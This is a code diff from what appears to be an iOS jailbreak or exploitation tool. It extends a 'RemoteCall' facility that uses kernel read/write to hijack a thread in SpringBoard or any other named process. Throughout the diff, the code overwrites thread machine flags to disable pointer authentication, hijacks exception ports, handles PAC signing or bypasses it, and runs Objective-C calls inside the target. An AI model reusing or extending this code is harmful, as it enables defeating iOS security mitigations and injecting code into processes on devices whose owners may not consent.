             @"cooperative signer thread did not publish its port");
@@ -9358,8 +9587,14 @@ static BOOL RCExecuteCooperativePACSignerWithJOPHashes(
         context->originalJOPHash = 0;
         context->redirectedJOPHash = 0;
     }
-    RCDuoCoopPACSetPhase(context, 2);
-    if (!RCDuoCoopPACWaitForPhase(context, 3, 10000)) {
+    atomic_store_explicit(&context->phase, 2, memory_order_release);
+    for (unsigned tick = 0; tick < 1000; ++tick) {
+        if (atomic_load_explicit(&context->phase,
+                                 memory_order_acquire) == 3) break;
+        usleep(10000);
+    }
+    if (atomic_load_explicit(&context->phase,
+                             memory_order_acquire) != 3) {
         if (error) *error = RCError(58,
             @"cooperative PAC signer did not complete in ten seconds");
         return NO;
@@ -9390,7 +9625,7 @@ static BOOL RCExecuteCooperativePACSignerWithJOPHashes(
             @"cooperative JOP hash oracle returned zero");
         return NO;
     }
-    RCDuoCoopPACSetPhase(context, 1);
+    atomic_store_explicit(&context->phase, 1, memory_order_release);
     return YES;
 }
 
@@ -9485,9 +9720,11 @@ cleanup:
         kRCDuoHelperTransportTimeoutMs, logger, &operationError, @"pac-signer-probe");
     if (quiesced && !signer.optionsMarked)
         RCDestroyPACSigner(&signer);
-    else
+    else {
         RCLog(logger,
             @"RC DUO PAC_SIGNER_PREFLIGHT quarantined=1 reboot_required=1");
+        RCDuoParkPACSigner(&signer, logger);
+    }
     if (MACH_PORT_VALID(selfMach))
         mach_port_deallocate(mach_task_self(), selfMach);
     if ((!passed || !quiesced || signer.optionsMarked) && error)
@@ -10901,6 +11138,8 @@ typedef struct {
     BOOL commandPending;
     BOOL commandDone;
     BOOL commandOK;
+    BOOL livePump;
+    unsigned livePumpMs;
     RCDuoGeneralCommandKind commandKind;
     char name[256];
     uint64_t address;
@@ -10912,6 +11151,7 @@ typedef struct {
     int errorCode;
     char errorMessage[512];
     pid_t targetPID;
+    char targetProcessName[32];
     uint64_t generation;
     pthread_t thread;
 } RCDuoGeneralSessionState;
@@ -11011,6 +11251,8 @@ static BOOL RCDuoGeneralWriteTarget(
 typedef struct {
     BOOL usable;
     uint64_t difftimeFn, runLoopFn, runLoopMode;
+    /* For the main-queue probe; 0 = not available, only the time counts. */
+    uint64_t msgSendFn, operationClass, queueClass;
 } RCDuoGeneralRelease;
 
 static RCDuoGeneralRelease RCDuoGeneralReleasePrepare(
@@ -11031,9 +11273,15 @@ static RCDuoGeneralRelease RCDuoGeneralReleasePrepare(
         RCDuoTranslateSharedCacheAddress(signer, mode, NO,
             &release.runLoopMode, &error, @"kCFRunLoopDefaultMode") &&
         release.runLoopMode;
+    release.msgSendFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT,
+                                                   "objc_msgSend");
+    release.operationClass = RCDuoClass(signer, "NSOperation");
+    release.queueClass = RCDuoClass(signer, "NSOperationQueue");
     RCLog(logger,
-          @"RC DUO GENERAL_HOLD release=%d budget_s=%d limit_s=%d error=%@",
-          release.usable, RCDuoHoldBudgetSeconds, RCDuoHoldLimitSeconds,
+          @"RC DUO GENERAL_HOLD release=%d probe=%d budget_s=%d limit_s=%d error=%@",
+          release.usable, release.msgSendFn && release.operationClass &&
+              release.queueClass,
+          RCDuoHoldBudgetSeconds, RCDuoHoldLimitSeconds,
           error.localizedDescription ?: @"none");
     return release;
 }
@@ -11051,23 +11299,61 @@ static BOOL RCDuoGeneralReleaseHold(
     if (!RCDuoTargetCheck(logger, error, @"general-session:release")) return NO;
     const double held = RCDuoHeldSeconds();
     if (release->usable) {
-        const uint64_t start = clock_gettime_nsec_np(CLOCK_UPTIME_RAW);
+#define RC_RELEASE_MSG(receiver, selector, count, arg, result) \
+        RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions, \
+            exceptionPort, pending, pendingActive, release->msgSendFn, \
+            receiver, selector, count, arg, 0, 0, 0, result, logger, error)
         /* Giving the thread back is what the limit asks for: do not refuse. */
         gRCDuoHoldLimitActive = NO;
-        const BOOL paused = RCDuoRemotePhasePause(signer, targetThread,
-            targetOriginalOptions, exceptionPort, pending, pendingActive,
-            RCDuoHoldReleaseSeconds, release->difftimeFn, release->runLoopFn,
-            release->runLoopMode, logger, error, @"general-session:release");
+        /* An empty operation on the main queue: it finishes only if the queue
+         * the watchdog waits on really runs during the break. */
+        uint64_t operation = 0, queue = 0;
+        BOOL ok = YES;
+        if (release->msgSendFn && release->operationClass &&
+            release->queueClass) {
+            ok = RC_RELEASE_MSG(release->operationClass, "new", 0, 0,
+                                &operation) &&
+                RC_RELEASE_MSG(release->queueClass, "mainQueue", 0, 0, &queue);
+            if (ok && operation && queue)
+                ok = RC_RELEASE_MSG(queue, "addOperation:", 1, operation, NULL);
+        }
+        const BOOL probing = operation && queue;
+        BOOL served = NO, returnedEarly = NO;
+        double ran = 0;
+        int tries = 0;
+        while (ok && !served && !returnedEarly &&
+               tries < RCDuoHoldReleaseTries) {
+            const uint64_t start = clock_gettime_nsec_np(CLOCK_UPTIME_RAW);
+            ok = RCDuoRemotePhasePause(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending, pendingActive,
+                RCDuoHoldReleaseSeconds, release->difftimeFn,
+                release->runLoopFn, release->runLoopMode, logger, error,
+                @"general-session:release");
+            const double part = (double)(clock_gettime_nsec_np(
+                CLOCK_UPTIME_RAW) - start) / 1e9;
+            ran += part;
+            tries++;
+            /* A run loop that returned at once served nothing. */
+            returnedEarly = part < RCDuoHoldReleaseSeconds / 2.0;
+            if (!ok || returnedEarly) break;
+            served = YES;
+            if (probing) {
+                uint64_t finished = 0;
+                ok = RC_RELEASE_MSG(operation, "isFinished", 0, 0, &finished);
+                served = (finished & 0xff) != 0;
+            }
+        }
+        if (ok && operation)
+            ok = RC_RELEASE_MSG(operation, "release", 0, 0, NULL);
+#undef RC_RELEASE_MSG
         gRCDuoHoldLimitActive = YES;
-        if (!paused) return NO;
-        const uint64_t end = clock_gettime_nsec_np(CLOCK_UPTIME_RAW);
-        const double ran = (double)(end - start) / 1e9;
-        /* A run loop that returned at once served nothing. */
-        release->usable = ran >= RCDuoHoldReleaseSeconds / 2.0;
+        if (!ok) return NO;
+        release->usable = served;
         RCLog(logger,
-              @"RC DUO GENERAL_RELEASE held_s=%.1f ran_s=%.1f served=%d",
-              held, ran, release->usable);
-        if (release->usable) gRCDuoHeldSinceNs = end;
+              @"RC DUO GENERAL_RELEASE held_s=%.1f ran_s=%.1f tries=%d probe=%d served=%d",
+              held, ran, tries, probing, served);
+        /* Not served: the time held keeps counting towards the limit. */
+        if (served) gRCDuoHeldSinceNs = clock_gettime_nsec_np(CLOCK_UPTIME_RAW);
         return YES;
     }
     if (held < RCDuoHoldLimitSeconds) return YES;
@@ -11109,6 +11395,20 @@ static BOOL RCDuoGeneralRunLoop(
             exceptionPort, pending, pendingActive, release->runLoopFn,
             run, 2, NULL, 0, reason, logger, error,
             @"general-session:loop-run");
+}
+
+/*
+ * How long the live pump lets SpringBoard run before it takes the thread back.
+ * Starts at base after a remote call and doubles while no call comes in: an
+ * idle live tweak then costs about five stops a second instead of thirty. The
+ * limit is also the longest a new call can wait for its turn.
+ */
+enum { RCDuoLivePumpMaxMs = 200 };
+static unsigned RCDuoLivePumpNextSlice(unsigned previous, unsigned base) {
+    if (!base) base = 25;
+    if (!previous || previous < base) return base;
+    return previous >= RCDuoLivePumpMaxMs / 2 ? RCDuoLivePumpMaxMs
+                                             : previous * 2;
 }
 
 static BOOL RCDuoGeneralSessionLoop(
@@ -11174,6 +11474,9 @@ static BOOL RCDuoGeneralSessionLoop(
     pthread_cond_broadcast(&gRCDuoGeneral.cond);
     pthread_mutex_unlock(&gRCDuoGeneral.mutex);
 
+    unsigned pumpLastMs = 0;
+    uint64_t pumpSlices = 0, pumpEarly = 0;
+
     RCLog(logger,
           @"RC DUO GENERAL_READY pid=%d gadget=0x%016llx arg=x%u",
           (int)targetPID, gadget, (unsigned)gadgetArg);
@@ -11186,6 +11489,8 @@ static BOOL RCDuoGeneralSessionLoop(
         uint64_t targetAddress = 0;
         void *buffer = NULL;
         size_t size = 0;
+        BOOL pumpSlice = NO;
+        unsigned pumpMs = 0;
 
         pthread_mutex_lock(&gRCDuoGeneral.mutex);
         const double holdAllowed = release.usable ?
@@ -11193,6 +11498,24 @@ static BOOL RCDuoGeneralSessionLoop(
         double holdLeft = holdAllowed - RCDuoHeldSeconds();
         while (!gRCDuoGeneral.commandPending && !gRCDuoGeneral.stop &&
                holdLeft > 0) {
+            if (gRCDuoGeneral.livePump && release.usable) {
+                /* The live pump runs SpringBoard's main run loop between
+                 * remote calls. Give a running call sequence a moment to
+                 * submit its next command before the thread is released. */
+                struct timespec grace = { .tv_sec = 0,
+                                          .tv_nsec = 5 * 1000000L };
+                pthread_cond_timedwait_relative_np(
+                    &gRCDuoGeneral.cond, &gRCDuoGeneral.mutex, &grace);
+                holdLeft = holdAllowed - RCDuoHeldSeconds();
+                if (gRCDuoGeneral.commandPending || gRCDuoGeneral.stop)
+                    break;
+                if (holdLeft > 0) {
+                    pumpSlice = YES;
+                    pumpMs = RCDuoLivePumpNextSlice(pumpLastMs,
+                                                    gRCDuoGeneral.livePumpMs);
+                }
+                break;
+            }
             struct timespec wait = {
                 .tv_sec = (time_t)holdLeft,
                 .tv_nsec = (long)((holdLeft - (time_t)holdLeft) * 1e9),
@@ -11205,6 +11528,48 @@ static BOOL RCDuoGeneralSessionLoop(
             gRCDuoGeneral.commandPending = NO;
             pthread_cond_broadcast(&gRCDuoGeneral.cond);
             pthread_mutex_unlock(&gRCDuoGeneral.mutex);
+            break;
+        }
+        if (pumpSlice) {
+            pthread_mutex_unlock(&gRCDuoGeneral.mutex);
+            uint64_t reason = 0;
+            NSError *pumpError = nil;
+            const uint64_t pumpStart = clock_gettime_nsec_np(CLOCK_UPTIME_RAW);
+            BOOL ok = RCDuoGeneralRunLoop(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending, pendingActive,
+                &release, pumpMs, &reason, logger, &pumpError);
+            BOOL targetLost = !*pendingActive ||
+                atomic_load(&gRCDuoTargetLoss) != KRWDuoSessionLossNone;
+            if (ok && !targetLost) {
+                const uint64_t pumpEnd = clock_gettime_nsec_np(CLOCK_UPTIME_RAW);
+                pumpLastMs = pumpMs;
+                pumpSlices++;
+                /* The root run loop serviced the watchdog and any pending UI
+                 * work, so this hold starts over. A run loop that returned at
+                 * once served nothing: the time held then keeps counting, and
+                 * the hold limit checks the main queue for real. */
+                if ((pumpEnd - pumpStart) / 1000000ULL >= pumpMs / 2)
+                    gRCDuoHeldSinceNs = pumpEnd;
+                else
+                    pumpEarly++;
+                continue;
+            }
+            NSError *fatal = pumpError ?: RCError(234,
+                @"SpringBoard's main run loop stopped while the live pump ran");
+            pthread_mutex_lock(&gRCDuoGeneral.mutex);
+            gRCDuoGeneral.livePump = NO;
+            gRCDuoGeneral.ready = NO;
+            gRCDuoGeneral.active = NO;
+            if (gRCDuoGeneral.commandPending) {
+                gRCDuoGeneral.commandPending = NO;
+                gRCDuoGeneral.commandOK = NO;
+                RCDuoGeneralStoreErrorLocked((int)fatal.code, fatal);
+                gRCDuoGeneral.commandDone = YES;
+            }
+            pthread_cond_broadcast(&gRCDuoGeneral.cond);
+            pthread_mutex_unlock(&gRCDuoGeneral.mutex);
+            lost = YES;
+            if (error) *error = fatal;
             break;
         }
         if (holdLeft <= 0) {
@@ -11230,6 +11595,7 @@ static BOOL RCDuoGeneralSessionLoop(
             pthread_mutex_unlock(&gRCDuoGeneral.mutex);
             break;
         }
+        pumpLastMs = 0;
         kind = gRCDuoGeneral.commandKind;
         memcpy(name, gRCDuoGeneral.name, sizeof(name));
         address = gRCDuoGeneral.address;
@@ -11337,6 +11703,10 @@ static BOOL RCDuoGeneralSessionLoop(
         if (lost) break;
     }
     gRCDuoHoldLimitActive = NO;
+    if (pumpSlices) {
+        RCLog(logger, @"RC DUO GENERAL_PUMP slices=%llu early=%llu",
+              pumpSlices, pumpEarly);
+    }
     if (lost) {
         RCLog(logger, @"RC DUO GENERAL_LOST reason=%d held_s=%.1f",
               atomic_load(&gRCDuoTargetLoss), RCDuoHeldSeconds());
@@ -11357,6 +11727,7 @@ static BOOL RCDuoGeneralSessionLoop(
 static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
                                BOOL runMemoryProbe, BOOL runGeneralSession,
                                BOOL targetNonMain,
+                               const char *targetProcessName,
                                void (^progress)(NSInteger),
                                pid_t *remotePID, krw_log_block_t logger,
                                NSError **error) {
@@ -11366,9 +11737,25 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
             @"RemoteCall milestone requires an exact supported x1 build");
         return NO;
     }
-    // An arm64 slice can execute PACIA as a no-op on this device. Reject it
-    // before touching the target, even if a future carrier clears the gate.
-    if (!krw_duo_pac_self_test(NULL, error)) return NO;
+    // LiveContainer loads Cyanide as a dylib in an arm64 host, where PACIA is
+    // a no-op. The x1 target path below switches SpringBoard to canonical
+    // NO_PTRAUTH state and needs no local signature, so keep going without a
+    // local PAC signer when the self-test reports that mode. The arm64e
+    // standalone path is unchanged when the self-test passes.
+    uint64_t pacSelfTestValue = 0;
+    NSError *pacSelfTestError = nil;
+    BOOL localPACSigning = krw_duo_pac_self_test(&pacSelfTestValue,
+                                                 &pacSelfTestError);
+    if (localPACSigning) {
+        RCLog(logger,
+              @"RC DUO PAC_SELF_TEST local=1 signed=0x%016llx fallback=0",
+              pacSelfTestValue);
+    } else {
+        RCLog(logger,
+              @"RC DUO PAC_SELF_TEST local=0 value=0x%016llx fallback=no-ptrauth reason=%@",
+              pacSelfTestValue,
+              pacSelfTestError.localizedDescription ?: @"unknown");
+    }
     if (!krw_is_ready()) {
         if (error) *error = RCError(2, @"KRW is not initialized");
         return NO;
@@ -11386,10 +11773,34 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
             @"Duo RemoteCall requires an authenticated worker I/O session on this boot");
         return NO;
     }
-    if (!(info.capabilities & KRWCapabilityArbitraryMappedRead) ||
-        !(info.capabilities & KRWCapabilityArbitraryMappedWrite)) {
-        if (error) *error = RCError(3, @"mapped kernel read/write unavailable");
-        return NO;
+    // The new KRW core always provides mapped kernel read/write.
+
+    // Upstream's dynamic resolver proves the live process/task/thread/IPC
+    // relationships from the kernelcache-derived PID-hash descriptor. On a
+    // 42-bit kernel RemoteCall must be Duo and must stay on the socket carrier:
+    // opening the old ANE bulk overlay can change an MTE tag before use.
+    NSString *layoutError = nil;
+    const BOOL kernel42 = (info.kernelBase >> 40) != 0xffffff;
+    if (!RCDemoResolveTarget(&layoutError)) {
+        if (kernel42) {
+            if (error) *error = RCError(69, [NSString stringWithFormat:
+                @"live RemoteCall layout did not resolve: %@",
+                layoutError ?: @"unknown error"]);
+            return NO;
+        }
+        RCLog(logger, @"RC DUO dynamic layout unavailable on 39-bit: %@",
+              layoutError ?: @"unknown error");
+    } else if (kernel42) {
+        if (RCDemoCurrentTarget() != RCDemoTargetDuo) {
+            if (error) *error = RCError(69,
+                @"42-bit RemoteCall did not resolve to the Duo layout");
+            return NO;
+        }
+        if (!krw_uses_socket_carrier()) {
+            if (error) *error = RCError(69,
+                @"42-bit RemoteCall requires the active socket carrier");
+            return NO;
+        }
     }
 
     const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
@@ -11413,6 +11824,9 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
     uint64_t machInfoAddress = 0, codeAddress = 0, astWordAddress = 0;
     uint64_t guardCode = 0, machInfo = RCOSReasonGuard;
     uint64_t astBit = 0, astWord = 0;
+    exception_mask_t masks = EXC_MASK_GUARD | EXC_MASK_BAD_ACCESS |
+        EXC_MASK_BAD_INSTRUCTION | EXC_MASK_BREAKPOINT | EXC_MASK_ARITHMETIC;
+    BOOL inheritedStaleActions = NO;
     BOOL actionsMayBeInstalled = NO;
     BOOL dummyMutexSafe = YES;
     BOOL guardPatched = NO, guardFieldsPatched = NO;
@@ -11423,17 +11837,21 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
     BOOL targetParked = NO;
     BOOL postTargetQuiesced = NO;
     BOOL targetNoPtrauthEnabled = NO;
+    BOOL machineFlagsLeft = NO;
     RCDuoPACSigner pacSigner;
     RCInitializePACSigner(&pacSigner);
     RCDuoExceptionMessage firstException = {0};
     RCDuoExceptionMessage returnException = {0};
     BOOL success = NO;
 
+    const char *wantedName =
+        (targetProcessName && targetProcessName[0]) ? targetProcessName : "SpringBoard";
+    const BOOL targetingSpringBoard = strcmp(wantedName, "SpringBoard") == 0;
     gRCProcFindLogger = logger;
-    RCLog(logger, @"RC DUO BEGIN slide=0x%016llx", info.kernelSlide);
+    RCLog(logger, @"RC DUO BEGIN target=%s slide=0x%016llx", wantedName, info.kernelSlide);
     if (runOverlay && progress) progress(0);
-    pid_t springBoardPID = RCTargetPIDFromArguments();
-    const BOOL springBoardPIDHinted = RCTargetPIDWasHinted();
+    pid_t springBoardPID = targetingSpringBoard ? RCTargetPIDFromArguments() : RCDemoPIDForName(wantedName);
+    const BOOL springBoardPIDHinted = targetingSpringBoard ? RCTargetPIDWasHinted() : (springBoardPID > 1);
     if (!RCReadSessionBegin(&operationError,
                             @"remote-call discovery")) goto cleanup;
     readSessionOpen = YES;
@@ -11471,12 +11889,12 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
             BOOL hintNameOK =
                 RCRead(targetProc + o->proc_name, hintName,
                        sizeof(hintName) - 1, &hintNameError,
-                       @"SpringBoard PID hint proc name") &&
-                strcmp(hintName, "SpringBoard") == 0;
+                       @"target PID hint proc name") &&
+                strcmp(hintName, wantedName) == 0;
             if (!hintNameOK) {
                 RCLog(gRCProcFindLogger,
-                      @"RC DUO PROC-FIND hint pid=%d was not SpringBoard — falling back to name walk",
-                      (int)springBoardPID);
+                      @"RC DUO PROC-FIND hint pid=%d was not %s — falling back to name walk",
+                      (int)springBoardPID, wantedName);
                 springBoardPID = -1;
                 operationError = nil;
                 if (!selfProc &&
@@ -11484,7 +11902,7 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
                                         &selfProc, &operationError)) {
                     goto cleanup;
                 }
-                if (!RCResolveProcByName("SpringBoard", info.kernelSlide,
+                if (!RCResolveProcByName(wantedName, info.kernelSlide,
                                          selfProc, &targetProc,
                                          &springBoardPID, &operationError)) {
                     goto cleanup;
@@ -11500,23 +11918,27 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
                                 &selfProc, &operationError)) {
             goto cleanup;
         }
-        if (!RCResolveProcByName("SpringBoard", info.kernelSlide,
+        if (!RCResolveProcByName(wantedName, info.kernelSlide,
                                  selfProc,
                                  &targetProc, &springBoardPID,
                                  &operationError)) {
             goto cleanup;
         }
     }
-    RCDuoTargetTrackBegin(springBoardPID);
+    RCDuoTargetTrackBegin(springBoardPID, wantedName);
     RCDeriveProcTaskOffset(selfProc);
     RCDeriveProcTaskOffset(targetProc);
     selfTask = selfProc + o->proc_task;
     targetTask = targetProc + o->proc_task;
     RCDiscoverA13TaskSharedSlideOffset(selfTask, targetTask, logger);
-    if (!RCRead32(selfTask + o->task_shared_region_slide,
+    // The scan may resolve a better shared-slide offset than the static table
+    // (e.g. 0x640 vs 0x648 on iPhone16,2/24B156); prefer it for the slide read.
+    uint32_t slideOff = TerminusResolvedTaskSharedSlideOffset
+        ? TerminusResolvedTaskSharedSlideOffset : o->task_shared_region_slide;
+    if (!RCRead32(selfTask + slideOff,
                   &selfSharedCacheSlide, &operationError,
                   @"remote-call self shared-cache slide") ||
-        !RCRead32(targetTask + o->task_shared_region_slide,
+        !RCRead32(targetTask + slideOff,
                   &targetSharedCacheSlide, &operationError,
                   @"remote-call target shared-cache slide")) {
         goto cleanup;
@@ -11528,10 +11950,10 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
 
     char targetName[17] = {0};
     if (!RCRead(targetProc + o->proc_name, targetName, sizeof(targetName) - 1,
-                &operationError, @"SpringBoard proc name") ||
-        strcmp(targetName, "SpringBoard") != 0) {
+                &operationError, @"target proc name") ||
+        strcmp(targetName, wantedName) != 0) {
         if (!operationError) operationError = RCError(40,
-            @"kernel PID hash did not resolve SpringBoard");
+            [NSString stringWithFormat:@"kernel PID hash did not resolve %s", wantedName]);
         goto cleanup;
     }
     targetListHead = targetTask + o->task_threads;
@@ -11598,21 +12020,34 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
             @"SpringBoard target-thread snapshot did not match");
         goto cleanup;
     }
-    if (originalActionsPointer != 0 &&
+    BOOL originalActionPortsClear = YES;
+    if (o->exception_action_size >= sizeof(uint64_t)) {
+        if (!RCExceptionActionPortsAreClear(
+                originalActionsPointer, masks, o->exception_action_size,
+                &originalActionPortsClear, &operationError,
+                @"original target exception actions")) goto cleanup;
+    } else if (originalActionsPointer != 0) {
+        originalActionPortsClear = NO;
+    }
+    if (!originalActionPortsClear &&
         !(targetOriginalMachineFlagsWord &
           RCArmMachineThreadDisableUserJOP)) {
         operationError = RCError(59,
             @"target thread had unrecognized pre-existing exception actions");
         goto cleanup;
     }
-    if (originalActionsPointer != 0) {
+    if (!originalActionPortsClear) {
         /* A previous RemoteCall process may have exited after restoring the
          * thread but before its null-port TRO rotation completed. The
          * persistent x1 state-mode bit is the provenance marker that lets the
          * next launch safely replace that stale action through XNU. */
+        inheritedStaleActions = YES;
         RCLog(logger,
             @"RC DUO HANDLER stale_action=0x%016llx provenance=no-ptrauth replacing=1",
             originalActionsPointer);
+    } else if (originalActionsPointer != 0) {
+        RCLog(logger,
+            @"RC DUO HANDLER allocated_actions=1 selected_ports=clear");
     }
     if ((targetRopKey | targetJopKey) == 0) {
         operationError = RCError(60, @"target PAC keys were both zero");
@@ -11735,9 +12170,14 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
             (uint64_t)getpidSlide, selfSharedCacheSlide]);
         goto cleanup;
     }
-    if (!RCPreparePACSigner(selfTask, targetRopKey, targetJopKey,
-                            &pacSigner, &operationError)) {
-        goto cleanup;
+    if (localPACSigning) {
+        if (!RCPreparePACSigner(selfTask, targetRopKey, targetJopKey,
+                                &pacSigner, &operationError)) {
+            goto cleanup;
+        }
+    } else {
+        RCLog(logger,
+              @"RC DUO PAC_SIGNER prepared=0 local_pac=0 mode=no-ptrauth");
     }
     pacSigner.localSharedCacheSlide = selfSharedCacheSlide;
     pacSigner.targetSharedCacheSlide = targetSharedCacheSlide;
@@ -11746,11 +12186,16 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
             &pacSigner, (uint64_t)(uintptr_t)getpidSymbol, YES,
             &targetGetpid, &operationError, @"getpid")) goto cleanup;
     RCLog(logger,
-          @"RC DUO PAC prepared thread=0x%016llx cooperative=1 self_slide=0x%08x target_slide=0x%08x target_getpid=0x%016llx",
-          pacSigner.kernelThread, selfSharedCacheSlide,
+          @"RC DUO PAC prepared thread=0x%016llx cooperative=%d self_slide=0x%08x target_slide=0x%08x target_getpid=0x%016llx",
+          pacSigner.kernelThread, localPACSigning ? 1 : 0, selfSharedCacheSlide,
           targetSharedCacheSlide, targetGetpid);
     if ([NSProcessInfo.processInfo.arguments
             containsObject:@"--rc-worker-getpid-preflight"]) {
+        if (!localPACSigning) {
+            operationError = RCError(69,
+                @"--rc-worker-getpid-preflight requires local PAC signing");
+            goto cleanup;
+        }
         uint64_t signedPC = 0, signedLR = 0;
         if (!RCExecutePACSigner(&pacSigner,
                 targetGetpid,
@@ -11831,8 +12276,6 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
         goto cleanup;
     }
 
-    exception_mask_t masks = EXC_MASK_GUARD | EXC_MASK_BAD_ACCESS |
-        EXC_MASK_BAD_INSTRUCTION | EXC_MASK_BREAKPOINT | EXC_MASK_ARITHMETIC;
     RCDuoTROPostWakePlan postWake = {
         .triggerAddress = astWordAddress,
         .triggerValue = astWord,
@@ -12171,9 +12614,54 @@ cleanup:
         }
     }
 
+    // Upstream's normal successful teardown clears the live action through
+    // XNU with a null port and verifies the selected action entries. Only fall
+    // back to the reboot latch when that proof is unavailable or fails.
+    if (actionsMayBeInstalled && success && !targetGone && !targetParked &&
+        !injectionPatched && !gRCDuoHelperQuarantined) {
+        NSError *clearError = nil;
+        if (RCClearTargetExceptionAction(
+                selfTask, targetProc, targetTask, targetThread,
+                targetCtid, dummyThreadMach, dummyThread, masks,
+                logger, &clearError)) {
+            uint64_t restoredFlags = inheritedStaleActions ?
+                targetOriginalMachineFlagsWord &
+                    ~(uint64_t)RCArmMachineThreadDisableUserJOP :
+                targetOriginalMachineFlagsWord;
+            uint64_t flagsReadback = 0;
+            NSError *flagsError = nil;
+            BOOL flagsRestored =
+                RCWrite64(targetThread + o->thread_machine_flags,
+                          restoredFlags, &flagsError,
+                          @"target machine flags restore") &&
+                RCRead64(targetThread + o->thread_machine_flags,
+                         &flagsReadback, &flagsError,
+                         @"target machine flags restore readback") &&
+                flagsReadback == restoredFlags;
+            actionsMayBeInstalled = NO;
+            if (flagsRestored) {
+                targetNoPtrauthEnabled = NO;
+                RCLog(logger,
+                    @"RC DUO HANDLER machine_flags=0x%016llx restored=1",
+                    restoredFlags);
+            } else {
+                machineFlagsLeft = YES;
+                gRCDuoCleanupRequiresReboot = YES;
+                gRCDuoCleanupRebootTargetPID = springBoardPID;
+                RCLog(logger,
+                    @"RC DUO CLEANUP machine_flags_restore_failed=%@ reboot_required=1",
+                    flagsError.localizedDescription ?: @"unknown");
+            }
+        } else {
+            RCLog(logger, @"RC DUO CLEANUP handler_clear_failed=%@",
+                  clearError.localizedDescription ?: @"unknown");
+        }
+    }
+
     // thread_set_exception_ports may replace and retire the captured threads_ro
     // allocation.  Never write targetTro+exc_actions after helper completion;
     // retain the live receive right until reboot instead.
+    gRCDuoCleanupReopenSuffices = NO;
     if (actionsMayBeInstalled && !targetGone) {
         gRCDuoCleanupRequiresReboot = YES;
         gRCDuoCleanupRebootTargetPID = springBoardPID;
@@ -12244,6 +12732,7 @@ cleanup:
     }
 
     BOOL helperReleaseSafe = postTargetQuiesced;
+    BOOL helpersReleased = YES;
     if (!targetParked && !helperReleaseSafe &&
         (MACH_PORT_VALID(dummyThreadMach) ||
          MACH_PORT_VALID(pacSigner.thread))) {
@@ -12259,6 +12748,7 @@ cleanup:
             thread_terminate(dummyThreadMach);
             mach_port_deallocate(mach_task_self(), dummyThreadMach);
         } else {
+            helpersReleased = NO;
             RCLog(logger,
                 @"RC DUO CLEANUP dummy_quarantined=1 reason=mutex-or-unload-unproven reboot_required=1");
         }
@@ -12267,10 +12757,18 @@ cleanup:
         if (helperReleaseSafe && !pacSigner.optionsMarked) {
             RCDestroyPACSigner(&pacSigner);
         } else {
+            helpersReleased = NO;
             RCLog(logger,
                   @"RC DUO CLEANUP pac_signer_quarantined=1 reboot_required=1");
+            RCDuoParkPACSigner(&pacSigner, logger);
         }
     }
+    // Everything but the handler was put back. The handler's receive right goes
+    // with this process, and the next one's session replaces the dead handler:
+    // seen on an iPhone18,2, same SpringBoard, new Cyanide process.
+    gRCDuoCleanupReopenSuffices = success && helpersReleased && !machineFlagsLeft &&
+        !gRCDuoHelperQuarantined && !targetParked && !injectionPatched &&
+        !guardPatched && !guardFieldsPatched;
     if (!actionsMayBeInstalled) RCDestroyPort(exceptionPort);
     if (!success && error) {
         *error = operationError ?: RCError(99, @"Duo RemoteCall failed");
@@ -12285,10 +12783,11 @@ cleanup:
 static void *RCDuoGeneralThreadMain(void *argument) {
     (void)argument;
     NSError *error = nil;
-    /* Match the proven one-shot path and target SpringBoard's first/main
+    /* Match the proven one-shot path and target the process's first/main
      * thread. The non-main second-thread target is the path that failed at
      * the post-wake trigger. */
-    BOOL ok = RCRunDuoRemoteCall(NO, NO, NO, YES, NO, nil, NULL,
+    BOOL ok = RCRunDuoRemoteCall(NO, NO, NO, YES, NO,
+                                 gRCDuoGeneral.targetProcessName, nil, NULL,
                                  gRCDuoGeneralLogger, &error);
 
     pthread_mutex_lock(&gRCDuoGeneral.mutex);
@@ -12307,6 +12806,12 @@ static void *RCDuoGeneralThreadMain(void *argument) {
 
 BOOL krw_duo_general_session_start(krw_log_block_t logger,
                                    NSError **error) {
+    return krw_duo_general_session_start_for_process("SpringBoard", logger, error);
+}
+
+BOOL krw_duo_general_session_start_for_process(const char *processName,
+                                               krw_log_block_t logger,
+                                               NSError **error) {
     pthread_once(&gRCDuoGeneralInitOnce, RCDuoGeneralInitOnce);
     pthread_mutex_lock(&gRCDuoGeneral.apiMutex);
     pthread_mutex_lock(&gRCDuoGeneral.mutex);
@@ -12326,9 +12831,14 @@ BOOL krw_duo_general_session_start(krw_log_block_t logger,
     gRCDuoGeneral.commandPending = NO;
     gRCDuoGeneral.commandDone = NO;
     gRCDuoGeneral.commandOK = NO;
+    gRCDuoGeneral.livePump = NO;
+    gRCDuoGeneral.livePumpMs = 25;
     gRCDuoGeneral.errorCode = 0;
     gRCDuoGeneral.errorMessage[0] = '\0';
     gRCDuoGeneral.targetPID = 0;
+    strlcpy(gRCDuoGeneral.targetProcessName,
+            (processName && processName[0]) ? processName : "SpringBoard",
+            sizeof(gRCDuoGeneral.targetProcessName));
     gRCDuoGeneral.generation = 0;
     gRCDuoGeneralLogger = logger;
     int createResult = pthread_create(&gRCDuoGeneral.thread, NULL,
@@ -12528,6 +13038,22 @@ BOOL krw_duo_general_run_loop(unsigned milliseconds, NSError **error) {
                               NULL, 0, NULL, error);
 }
